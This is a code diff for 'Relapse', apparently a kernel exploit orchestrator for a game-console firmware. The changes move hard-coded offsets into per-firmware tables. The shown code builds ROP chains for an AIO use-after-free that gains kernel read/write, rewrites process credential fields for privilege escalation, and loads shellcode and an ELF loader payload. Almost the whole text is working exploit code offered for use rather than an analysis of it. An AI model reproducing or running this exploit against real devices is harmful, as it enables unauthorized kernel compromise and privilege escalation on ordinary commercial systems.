@@ -14,10 +14,9 @@ Flow:
 import struct
 import time
 import os
-import rop
 import hashlib
 from rop import (
-    Rop, wrap,
+    Rop, wrap, N_OFF_CONN_FD,
     PROC_P_UCRED, PROC_P_FD, PROC_P_PID, PROC_P_DYNLIB, PROC_P_VMSPACE,
     UCRED_CR_UID, UCRED_CR_RUID, UCRED_CR_SVUID, UCRED_CR_NGROUPS,
     UCRED_CR_RGID, UCRED_CR_SVGID,
@@ -84,10 +83,10 @@ _POST_ESC_MCPY_DISPS = (
 )
 
 
-def _patch_post_esc(bin_data):
+def _patch_post_esc(bin_data, sn):
     """Translate post_esc.bin's baked-in 13.20 mcpy-relative offsets."""
     data = bytearray(bin_data)
-    base = rop.N_SESSION_HEAD - rop.N_PLT_MEMCPY
+    base = sn['session_head'] - sn['plt_memcpy']
     for old, delta in _POST_ESC_MCPY_DISPS:
         pat = struct.pack('<I', old)
         pos = data.find(pat)
@@ -111,15 +110,15 @@ class RelapseOrchestrator(RelapseStageMixin):
         self.fw = fw
         self.ko = ko
 
-        ro = RELAPSE_OFFSETS.get(fw)
+        ro = RELAPSE_OFFSETS.get(fw.version)
         if ro is None:
-            raise ValueError(f'No relapse offsets for firmware {fw}')
+            raise ValueError(f'No relapse offsets for firmware {fw.version}')
         self.ro = ro
         self.tune = RELAPSE_TUNE
 
-        buf_off = buf_data_off if buf_data_off is not None else rop.N_BUF_RECV
+        buf_off = buf_data_off if buf_data_off is not None else self.fw.sn['buf_recv']
         self.BUF = N + buf_off
-        self.CONN_FD_LOC = self.N + rop.N_OFF_CONN_FD
+        self.CONN_FD_LOC = self.N + N_OFF_CONN_FD
         self.SCRATCH = self.BUF + 0x2000
         self.CHAIN_A = N + buf_off + 0x7E90
         self.CHAIN_B = N + buf_off + 0x41E90
@@ -152,7 +151,7 @@ class RelapseOrchestrator(RelapseStageMixin):
 
     def _new_rop(self, base_off=0x50):
         dest = self._cur_dest()
-        return Rop(self.N, self.LC, self.LK, dest + base_off,
+        return Rop(self.N, self.LC, self.LK, dest + base_off, fw=self.fw,
                    conn_fd_loc=self.CONN_FD_LOC)
 
     def _reload_dest(self):
@@ -221,7 +220,7 @@ class RelapseOrchestrator(RelapseStageMixin):
     def run(self, diag=False):
         print(f'\n{"="*64}')
         print(f'  RELAPSE: AIO multi-wait mode-0 UAF → kernel R/W')
-        print(f'  FW {self.fw} | kbase=0x{self.kbase:x}')
+        print(f'  FW {self.fw.version} | kbase=0x{self.kbase:x}')
         print(f'{"="*64}\n')
 
         try:
@@ -256,7 +255,7 @@ class RelapseOrchestrator(RelapseStageMixin):
         kexp_bin = open(kexp_path, 'rb').read()
         elfldr_bin = open(payload_path, 'rb').read()
         post_esc_raw = open(os.path.join(base_dir, 'external/post_esc.bin'), 'rb').read()
-        post_esc_bin = _patch_post_esc(post_esc_raw)
+        post_esc_bin = _patch_post_esc(post_esc_raw, self.fw.sn)
         repair_bin = open(os.path.join(base_dir,
                                        'external/post_return_repair.bin'), 'rb').read()
         if hashlib.sha256(repair_bin).hexdigest() != POST_RETURN_REPAIR_SHA256:
@@ -569,7 +568,7 @@ class RelapseOrchestrator(RelapseStageMixin):
         # jitshm+mmap+memcpy for kexp, mmap+memcpy for elfldr, pthread_create+join.
         PAGE_SIZE = 0x4000
         allproc_addr = self.kbase + self.ko['allproc']
-        from rop import LK as LK_OFFSETS
+        LK_OFFSETS = self.fw.lk
 
         print(f'\n[*] Loading shellcode + binaries...')
         post_esc_entry_off = 0x1C0
@@ -667,11 +666,11 @@ class RelapseOrchestrator(RelapseStageMixin):
         # +0xD8: fn_mmap
         args += struct.pack('<Q', self.LK + LK_OFFSETS['mmap'])
         # +0xE0: fn_pthread_create
-        args += struct.pack('<Q', self.N + rop.N_PLT_PTHREAD_CREATE)
+        args += struct.pack('<Q', self.N + self.fw.sn['plt_pthread_create'])
         # +0xE8: fn_pthread_join
-        args += struct.pack('<Q', self.N + rop.N_PLT_PTHREAD_JOIN)
+        args += struct.pack('<Q', self.N + self.fw.sn['plt_pthread_join'])
         # +0xF0: fn_memcpy
-        args += struct.pack('<Q', self.N + rop.N_PLT_MEMCPY)
+        args += struct.pack('<Q', self.N + self.fw.sn['plt_memcpy'])
         # +0xF8: allproc_addr
         args += struct.pack('<Q', allproc_addr)
         # +0x100: kexp_staging
@@ -931,16 +930,17 @@ class RelapseOrchestrator(RelapseStageMixin):
 
 
 def build_chain_relapse(N, LC, LK_base, base, kernel_base, ko,
-                        buf_data_off=None):
+                        fw=None, buf_data_off=None):
     """Bootstrap chain: echo test + reload_loop into CHAIN_B."""
-    buf_off = buf_data_off if buf_data_off is not None else rop.N_BUF_RECV
+    r = Rop(N, LC, LK_base, base, fw=fw)
+    sn = r.fw.sn
+    buf_off = buf_data_off if buf_data_off is not None else sn['buf_recv']
     BUF = N + buf_off
     CHAIN_B = N + buf_off + 0x41E90
     RELOAD_SIZE = _RELOAD_SIZE
-    CONN_FD_LOC = N + rop.N_OFF_CONN_FD
+    CONN_FD_LOC = N + N_OFF_CONN_FD
     POOL_FD_LOC = BUF + 0x1000
-
-    r = Rop(N, LC, LK_base, base, conn_fd_loc=CONN_FD_LOC)
+    r.conn_fd_loc = CONN_FD_LOC
 
     mp_slot = r.pos() + 8
     r.pop_rdi(0); r.pop_rsi(0); r.call_lk('pipe2')
@@ -951,11 +951,11 @@ def build_chain_relapse(N, LC, LK_base, base, kernel_base, ko,
     # so DHCPv6 receive processing cannot clobber it.
     r.align()
     r.set_args(CONN_FD_LOC, POOL_FD_LOC, 8)
-    r.call_n(rop.N_PLT_MEMCPY)
+    r.call_n(sn['plt_memcpy'])
 
     r.nop()
     m0 = r.pos() + 8
-    r.pop_rdi(0); r.call_n(rop.N_SENDNOTIF)
+    r.pop_rdi(0); r.call_n(sn['sendnotif'])
 
     buf_slot = r.tcp_send(8)
 
